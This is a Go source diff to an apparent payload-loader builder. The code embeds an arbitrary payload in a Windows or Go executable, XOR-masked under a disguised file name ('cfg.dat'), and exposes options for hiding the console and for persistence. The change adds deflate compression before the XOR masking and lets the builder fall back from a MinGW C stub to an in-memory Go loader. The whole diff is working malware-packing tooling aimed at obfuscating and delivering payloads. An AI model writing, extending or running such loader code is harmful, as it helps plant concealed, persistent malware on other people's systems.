@@ -2,6 +2,7 @@ package loader
 
 import (
 	"bytes"
+	"compress/flate"
 	"context"
 	"crypto/rand"
 	"encoding/base64"
@@ -28,8 +29,18 @@ func Build(opts Options) (*Result, error) {
 		return nil, err
 	}
 	mintUniqueness(&opts)
-	if useMingwC(opts) {
-		return buildWindowsC(opts)
+	if err := prepareEmbed(&opts); err != nil {
+		return nil, err
+	}
+	if useMingwC(opts) && !opts.ForceGo {
+		if _, ccErr := lookMingw(opts.GOARCH); ccErr == nil {
+			return buildWindowsC(opts)
+		} else if opts.DiskDLL {
+			// The DLL-drop host exists only as the C stub.
+			return nil, ccErr
+		}
+		// No MinGW on this host (e.g. the slim Docker image): fall back to the Go
+		// loader, which does the same in-memory overlay. Engine reports "go".
 	}
 	goBin, err := lookGo()
 	if err != nil {
@@ -49,7 +60,10 @@ func Build(opts Options) (*Result, error) {
 	if opts.GOOS == "windows" {
 		embedName = "cfg.dat"
 	}
-	payload := xorCopy(opts.Payload, combinedXORKey(opts))
+	payload := opts.embedBlob
+	if payload == nil {
+		payload = xorCopy(opts.Payload, combinedXORKey(opts))
+	}
 	if err := os.WriteFile(filepath.Join(dir, embedName), payload, 0o600); err != nil {
 		return nil, err
 	}
@@ -122,7 +136,38 @@ func Build(opts Options) (*Result, error) {
 		HideConsole: opts.HideConsole,
 		Persistence: opts.Persistence,
 		PayloadSize: len(opts.Payload),
+		Engine:      "go",
 	}, nil
+}
+
+// prepareEmbed deflates the payload (raw deflate, tinfl-compatible) and XOR-masks
+// the result for embedding. Skipped when disabled, on non-Windows targets, on the
+// DLL-drop path, for tiny payloads, or when deflate does not actually shrink
+// (already-compressed blobs).
+func prepareEmbed(opts *Options) error {
+	opts.embedBlob = nil
+	opts.compressed = false
+	opts.rawLen = len(opts.Payload)
+	if opts.GOOS != "windows" || opts.DiskDLL || opts.NoCompress || len(opts.Payload) <= 4096 {
+		return nil
+	}
+	var buf bytes.Buffer
+	w, err := flate.NewWriter(&buf, flate.BestCompression)
+	if err != nil {
+		return err
+	}
+	if _, err := w.Write(opts.Payload); err != nil {
+		return err
+	}
+	if err := w.Close(); err != nil {
+		return err
+	}
+	if buf.Len() >= len(opts.Payload)*95/100 {
+		return nil
+	}
+	opts.embedBlob = xorCopy(buf.Bytes(), combinedXORKey(*opts))
+	opts.compressed = true
+	return nil
 }
 
 func ensureXORKey(opts *Options) {
